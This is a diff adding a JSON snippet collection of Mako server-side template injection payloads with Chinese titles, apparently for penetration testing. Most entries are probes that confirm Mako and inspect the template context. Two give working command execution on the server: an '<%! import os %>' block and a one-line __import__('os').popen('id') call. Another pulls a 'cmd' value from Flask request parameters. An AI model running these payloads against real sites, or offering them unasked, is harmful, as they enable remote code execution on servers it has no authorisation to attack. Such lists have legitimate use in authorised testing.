@@ -1,0 +1,42 @@
+[
+  {
+    "title": "算术探测 ${ }",
+    "text": "${7*7}"
+  },
+  {
+    "title": "代码块写入输出（context.write）",
+    "text": "<%\ncontext.write(str(7*7))\n%>"
+  },
+  {
+    "title": "模块导入 <%! %> + os.system（有回显需注意）",
+    "text": "<%!\nimport os\n%>\n${os.popen('id').read()}"
+  },
+  {
+    "title": "__import__ 单行（无 <%! import）",
+    "text": "${__import__('os').popen('id').read()}"
+  },
+  {
+    "title": "过滤器链（h / trim / u）",
+    "text": "${\"<tag>v</tag>\" | h,trim}"
+  },
+  {
+    "title": "locals() 探测上下文",
+    "text": "${locals()}"
+  },
+  {
+    "title": "无回显思路：__M_writer / context.write（示意）",
+    "text": "${str(__M_writer)}"
+  },
+  {
+    "title": "GET 参数带入（与 Flask request 注入）",
+    "text": "${request.args.get('cmd') or 'nocmd'}"
+  },
+  {
+    "title": "%for 结构探测（确认 Mako）",
+    "text": "%for a in (1,2,3):\n1\n%endfor"
+  },
+  {
+    "title": "%% 转义百分号",
+    "text": "100%% OK"
+  }
+]
